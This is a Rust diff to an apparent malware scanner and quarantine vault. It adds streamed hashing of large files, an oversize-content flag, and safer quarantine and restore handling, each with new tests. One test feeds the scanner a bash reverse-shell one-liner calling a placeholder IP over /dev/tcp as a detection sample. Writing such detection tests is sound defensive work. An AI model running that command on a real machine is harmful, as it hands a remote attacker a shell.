@@ -243,11 +243,11 @@ impl SbkScanner {
         self.scan_bytes(path, &bytes)
     }
 
-    /// Scan a file over [`MAX_SCAN_BYTES`] without loading it. Only model files (model
-    /// extension, ZIP or pickle header) are read: BLAKE3 is streamed for the hash check and the
-    /// pickle is inspected by reading only the pickle (ZIP entries located through the central
-    /// directory, or the head of a legacy pickle). Other large files (videos, disk images) are
-    /// not read at all, and text patterns and YARA rules never run on large files.
+    /// Scan a file over [`MAX_SCAN_BYTES`] without loading it. BLAKE3 is streamed for the hash
+    /// check on every file; model files (model extension, ZIP or pickle header) also get the
+    /// pickle inspected by reading only the pickle (ZIP entries located through the central
+    /// directory, or the head of a legacy pickle). Text patterns and YARA rules never run on
+    /// large files.
     /// Returns the detections and the file hash, if it was computed.
     pub fn scan_large_file(&self, path: &Path) -> (Vec<Detection>, Option<String>) {
         let Ok(mut f) = fs::File::open(path) else {
@@ -256,9 +256,7 @@ impl SbkScanner {
         let mut head = Vec::new();
         let _ = (&mut f).take(64).read_to_end(&mut head);
         let is_zip = head.starts_with(b"PK\x03\x04");
-        if !(is_zip || pickle::looks_like_binary_pickle(&head) || is_pickle_model_ext(path)) {
-            return (vec![], None);
-        }
+        // Every large file is hashed (streamed), so known-bad hashes are found whatever the type.
         let mut hasher = blake3::Hasher::new();
         let mut buf = vec![0u8; 64 * 1024];
         if f.seek(SeekFrom::Start(0)).is_err() {
@@ -288,6 +286,9 @@ impl SbkScanner {
         }
 
         let model_ext = is_pickle_model_ext(path);
+        if !(is_zip || pickle::looks_like_binary_pickle(&head) || model_ext) {
+            return (out, Some(hash));
+        }
         if is_zip {
             let entries = zip_pkl_entries_from_file(&mut f, len, MAX_ZIP_PICKLE);
             out.extend(judge_zip_pickles(path, entries, &hash));
@@ -338,11 +339,21 @@ impl SbkScanner {
     /// Scan in-memory content as if it were the file at `path` (the path is used for
     /// reporting and extension-based model checks only; nothing is read or written).
     pub fn scan_bytes(&self, path: &Path, bytes: &[u8]) -> Vec<Detection> {
-        if bytes.len() > MAX_SCAN_BYTES {
-            return vec![];
-        }
         let hash = blake3_hex(bytes);
         let mut out = Vec::new();
+        // Too big to inspect in memory: say so instead of returning a clean-looking empty list.
+        // (Files go through `scan_file`, which streams large ones.)
+        let oversize = bytes.len() > MAX_SCAN_BYTES;
+        if oversize {
+            out.push(Detection {
+                rule_id: "SBK-UNINSPECTED-OVERSIZE".into(),
+                category: "scan:uninspected".into(),
+                level: ThreatLevel::Medium,
+                target: path.display().to_string(),
+                detail: format!("content larger than {} MiB was only hash-checked, not inspected; scan the file on disk instead", MAX_SCAN_BYTES >> 20),
+                blake3: Some(hash.clone()),
+            });
+        }
 
         // Stage 1: O(1) BLAKE3 Hash Filter
         if self.malicious_hashes.contains(&hash) {
@@ -354,6 +365,10 @@ impl SbkScanner {
                 detail: "Matched known malicious BLAKE3 signature (e.g. EICAR / Threat Feed)".into(),
                 blake3: Some(hash.clone()),
             });
+        }
+
+        if oversize {
+            return out;
         }
 
         // Stage 2: AI Model Backdoor Inspection. Model extensions, any ZIP, and any binary
@@ -615,6 +630,8 @@ const MAX_ZIP_PICKLE: usize = 64 * 1024 * 1024;
 const MAX_ZIP_PICKLE_ENTRIES: usize = 256;
 /// Largest file read whole into memory; larger files go through [`SbkScanner::scan_large_file`].
 const MAX_SCAN_BYTES: usize = 16 * 1024 * 1024;
+/// Largest file `QuarantineVault::quarantine_file` encrypts (it is read whole).
+const MAX_QUARANTINE_BYTES: u64 = 1 << 30;
 
 /// Static Python Pickle / PyTorch model RCE scanner.
 /// Walks the pickle opcodes and judges every import the stream would perform on load
@@ -1036,6 +1053,12 @@ impl QuarantineVault {
     pub fn open(vault_dir: impl AsRef<Path>, master_key: [u8; 32], tier: CryptoTier) -> Result<Self, SbkError> {
         let dir = vault_dir.as_ref().to_path_buf();
         fs::create_dir_all(&dir)?;
+        // Owner-only: file names and manifests reveal what was quarantined and from where.
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+            fs::set_permissions(&dir, fs::Permissions::from_mode(0o700))?;
+        }
         Ok(Self {
             vault_dir: dir,
             master_key,
@@ -1044,27 +1067,54 @@ impl QuarantineVault {
     }
 
     /// Encrypt and quarantine `target`, removing the live threat file while storing a rollback manifest.
+    /// Symbolic links are refused (removing a link would leave the payload in place), and files
+    /// over [`MAX_QUARANTINE_BYTES`] are refused because they are encrypted in memory.
     pub fn quarantine_file(&self, target: &Path, reason: &str) -> Result<QuarantineRecord, SbkError> {
-        let bytes = fs::read(target)?;
+        use usn_crypto::EntropyProvider;
+        let refuse = |msg: String| SbkError::Io(std::io::Error::other(msg));
+        let meta = fs::symlink_metadata(target)?;
+        if meta.file_type().is_symlink() {
+            return Err(refuse(format!("{} is a symbolic link; quarantine the file it points to instead", target.display())));
+        }
+        if !meta.is_file() {
+            return Err(refuse(format!("{} is not a regular file", target.display())));
+        }
+        if meta.len() > MAX_QUARANTINE_BYTES {
+            return Err(refuse(format!(
+                "{} is too large to quarantine ({} bytes, limit {} MiB); isolate it by hand",
+                target.display(),
+                meta.len(),
+                MAX_QUARANTINE_BYTES >> 20
+            )));
+        }
+        // Record the real location (no `..`, no symlinked parent directories) for restore.
+        let target = fs::canonicalize(target)?;
+        let mut bytes = Vec::new();
+        fs::File::open(&target)?.take(MAX_QUARANTINE_BYTES + 1).read_to_end(&mut bytes)?;
+        if bytes.len() as u64 > MAX_QUARANTINE_BYTES {
+            return Err(refuse(format!("{} grew past the quarantine size limit while being read", target.display())));
+        }
         let original_blake3 = blake3_hex(&bytes);
         #[cfg(unix)]
         let mode = {
             use std::os::unix::fs::PermissionsExt;
-            Some(fs::metadata(target)?.permissions().mode() & 0o7777)
+            Some(meta.permissions().mode() & 0o7777)
         };
         #[cfg(not(unix))]
         let mode = None;
+        // Random suffix: identical files quarantined in the same millisecond get distinct ids.
+        let mut nonce = [0u8; 6];
+        usn_crypto::OsEntropyProvider.fill_bytes(&mut nonce);
         let id = format!(
-            "q-{}-{}",
+            "q-{}-{}-{}",
             Utc::now().timestamp_millis(),
-            &original_blake3[..8]
+            &original_blake3[..8],
+            hex::encode(nonce)
         );
         let aad = format!("usulnyuk-quarantine:{id}:{}", target.display());
         let sealed = seal_symmetric(self.tier, &self.master_key, &bytes, aad.as_bytes())?;
 
         let sealed_path = self.vault_dir.join(format!("{id}.qbox"));
-        fs::write(&sealed_path, serde_json::to_vec(&sealed)?)?;
-
         let record = QuarantineRecord {
             id: id.clone(),
             original_path: target.display().to_string(),
@@ -1075,17 +1125,25 @@ impl QuarantineVault {
             sealed_path: sealed_path.display().to_string(),
             mode,
         };
-
         let manifest_path = self.vault_dir.join(format!("{id}.meta.json"));
-        fs::write(&manifest_path, serde_json::to_vec_pretty(&record)?)?;
+
+        // Both vault files must be durable before the original goes away.
+        write_durable_new(&sealed_path, &serde_json::to_vec(&sealed)?)?;
+        write_durable_new(&manifest_path, &serde_json::to_vec_pretty(&record)?)?;
+        #[cfg(unix)]
+        fs::File::open(&self.vault_dir)?.sync_all()?;
 
         // Remove live malicious file once safely encrypted in vault
-        fs::remove_file(target)?;
+        fs::remove_file(&target)?;
         Ok(record)
     }
 
     /// 1-Click lossless rollback for false-positive recovery.
     pub fn restore_item(&self, id: &str) -> Result<PathBuf, SbkError> {
+        // Ids are generated as `q-<ms>-<hex>-<hex>`; anything else could name a path outside the vault.
+        if id.is_empty() || !id.chars().all(|c| c.is_ascii_alphanumeric() || c == '-') {
+            return Err(SbkError::RecordNotFound(id.to_string()));
+        }
         let manifest_path = self.vault_dir.join(format!("{id}.meta.json"));
         if !manifest_path.exists() {
             return Err(SbkError::RecordNotFound(id.to_string()));
@@ -1119,6 +1177,27 @@ impl QuarantineVault {
         }
         Ok(dest)
     }
+}
+
+/// Write `data` to a new file at `path` crash-safely: temp file, fsync, then rename.
+/// Fails if `path` already exists.
+fn write_durable_new(path: &Path, data: &[u8]) -> std::io::Result<()> {
+    use std::io::Write;
+    if fs::symlink_metadata(path).is_ok() {
+        return Err(std::io::Error::new(std::io::ErrorKind::AlreadyExists, format!("{} already exists", path.display())));
+    }
+    let name = path.file_name().map(|n| n.to_string_lossy().into_owned()).unwrap_or_default();
+    let tmp = path.with_file_name(format!(".{name}.tmp"));
+    let result = (|| {
+        let mut f = fs::OpenOptions::new().write(true).create_new(true).open(&tmp)?;
+        f.write_all(data)?;
+        f.sync_all()?;
+        fs::rename(&tmp, path)
+    })();
+    if result.is_err() {
+        let _ = fs::remove_file(&tmp);
+    }
+    result
 }
 
 #[cfg(test)]
@@ -1159,11 +1238,12 @@ mod tests {
 
         // Quarantine & 1-Click Rollback
         let vault = QuarantineVault::open(dir.join("vault"), [0x77u8; 32], CryptoTier::StandardAes).unwrap();
+        let canonical = fs::canonicalize(&bad_model).unwrap();
         let rec = vault.quarantine_file(&bad_model, "SBK-AI-MODEL-RCE").unwrap();
         assert!(!bad_model.exists());
 
         let restored = vault.restore_item(&rec.id).unwrap();
-        assert_eq!(restored, bad_model);
+        assert_eq!(restored, canonical);
         assert!(bad_model.exists());
 
         // Agent Firewall check
@@ -1182,6 +1262,105 @@ mod tests {
         assert!(sc.scan_bytes(Path::new("a.php"), &php).iter().any(|d| d.rule_id == "SBK-WEBSHELL-PHP"));
         let sh = b"\xff\xfe#!/bin/sh\nbash -i >& /dev/tcp/198.51.100.1/4444 0>&1\n";
         assert!(sc.scan_bytes(Path::new("a.sh"), sh).iter().any(|d| d.rule_id == "SBK-REVSHELL"));
+    }
+
+    fn vault_test_dir(tag: &str) -> PathBuf {
+        let dir = std::env::temp_dir().join(format!("usn_sbk_vault_{tag}_{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        fs::create_dir_all(&dir).unwrap();
+        dir
+    }
+
+    #[test]
+    fn identical_files_quarantined_together_keep_separate_records() {
+        let dir = vault_test_dir("ids");
+        let vault = QuarantineVault::open(dir.join("vault"), [7u8; 32], CryptoTier::StandardAes).unwrap();
+        let (a, b) = (dir.join("a.pkl"), dir.join("b.pkl"));
+        let mut ids = Vec::new();
+        for _ in 0..20 {
+            fs::write(&a, b"same").unwrap();
+            fs::write(&b, b"same").unwrap();
+            let ra = vault.quarantine_file(&a, "t").unwrap();
+            let rb = vault.quarantine_file(&b, "t").unwrap();
+            assert_ne!(ra.id, rb.id);
+            assert_eq!(vault.restore_item(&ra.id).unwrap(), fs::canonicalize(&dir).unwrap().join("a.pkl"));
+            assert_eq!(vault.restore_item(&rb.id).unwrap(), fs::canonicalize(&dir).unwrap().join("b.pkl"));
+            fs::remove_file(&a).unwrap();
+            fs::remove_file(&b).unwrap();
+            ids.push(ra.id);
+            ids.push(rb.id);
+        }
+        ids.sort();
+        ids.dedup();
+        assert_eq!(ids.len(), 40);
+        // Nothing but finished records is left in the vault (no temp files).
+        let names: Vec<String> = fs::read_dir(dir.join("vault")).unwrap().map(|e| e.unwrap().file_name().to_string_lossy().into_owned()).collect();
+        assert!(names.iter().all(|n| n.ends_with(".qbox") || n.ends_with(".meta.json")), "{names:?}");
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn quarantine_refuses_symlinks_and_restore_never_writes_through_one() {
+        use std::os::unix::fs::{symlink, PermissionsExt};
+        let dir = vault_test_dir("link");
+        let vault = QuarantineVault::open(dir.join("vault"), [7u8; 32], CryptoTier::StandardAes).unwrap();
+        let mode = fs::metadata(dir.join("vault")).unwrap().permissions().mode() & 0o777;
+        assert_eq!(mode, 0o700, "vault dir mode {mode:o}");
+
+        let payload = dir.join("payload.pkl");
+        fs::write(&payload, b"x").unwrap();
+        let link = dir.join("link.pkl");
+        symlink(&payload, &link).unwrap();
+        assert!(vault.quarantine_file(&link, "t").is_err());
+        assert!(payload.exists() && fs::symlink_metadata(&link).is_ok());
+
+        // Restore refuses a symlink planted at the original path.
+        let rec = vault.quarantine_file(&payload, "t").unwrap();
+        let elsewhere = dir.join("elsewhere");
+        symlink(&elsewhere, &payload).unwrap();
+        assert!(vault.restore_item(&rec.id).is_err());
+        assert!(!elsewhere.exists());
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn quarantine_paths_and_ids_are_validated() {
+        let dir = vault_test_dir("paths");
+        let vault = QuarantineVault::open(dir.join("vault"), [7u8; 32], CryptoTier::StandardAes).unwrap();
+        fs::create_dir_all(dir.join("sub")).unwrap();
+        fs::write(dir.join("x.pkl"), b"x").unwrap();
+        let rec = vault.quarantine_file(&dir.join("sub/../x.pkl"), "t").unwrap();
+        assert_eq!(PathBuf::from(&rec.original_path), fs::canonicalize(&dir).unwrap().join("x.pkl"));
+        assert!(rec.id.chars().all(|c| c.is_ascii_alphanumeric() || c == '-'), "{}", rec.id);
+        for bad in ["", "../x", "a/b", "q-1.meta", "q_1"] {
+            assert!(matches!(vault.restore_item(bad), Err(SbkError::RecordNotFound(_))), "{bad}");
+        }
+        // Files over the size cap are refused before anything is read (sparse file, no disk use).
+        let big = dir.join("big.bin");
+        fs::File::create(&big).unwrap().set_len(MAX_QUARANTINE_BYTES + 1).unwrap();
+        let err = vault.quarantine_file(&big, "t").unwrap_err().to_string();
+        assert!(err.contains("too large"), "{err}");
+        assert!(big.exists());
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn oversize_content_is_flagged_and_large_files_are_always_hashed() {
+        let mut big = crate::fixtures::EVIL_PICKLE.to_vec();
+        big.resize(MAX_SCAN_BYTES + 1, 0);
+        let dets = SbkScanner::new().scan_bytes(Path::new("m.pkl"), &big);
+        assert!(dets.iter().any(|d| d.rule_id == "SBK-UNINSPECTED-OVERSIZE" && d.level == ThreatLevel::Medium), "{dets:?}");
+
+        let dir = vault_test_dir("bighash");
+        let data: Vec<u8> = (0..(MAX_SCAN_BYTES as u32 + 10)).map(|i| (i.wrapping_mul(2654435761) >> 13) as u8).collect();
+        let f = dir.join("big.exe");
+        fs::write(&f, &data).unwrap();
+        let mut sc = SbkScanner::new();
+        sc.add_malicious_hash(blake3_hex(&data));
+        assert!(sc.scan_file(&f).iter().any(|d| d.rule_id == "SBK-HASH-MATCH"));
+        assert_eq!(sc.scan_large_file(&f).1, Some(blake3_hex(&data)));
+        let _ = fs::remove_dir_all(&dir);
     }
 
     #[test]
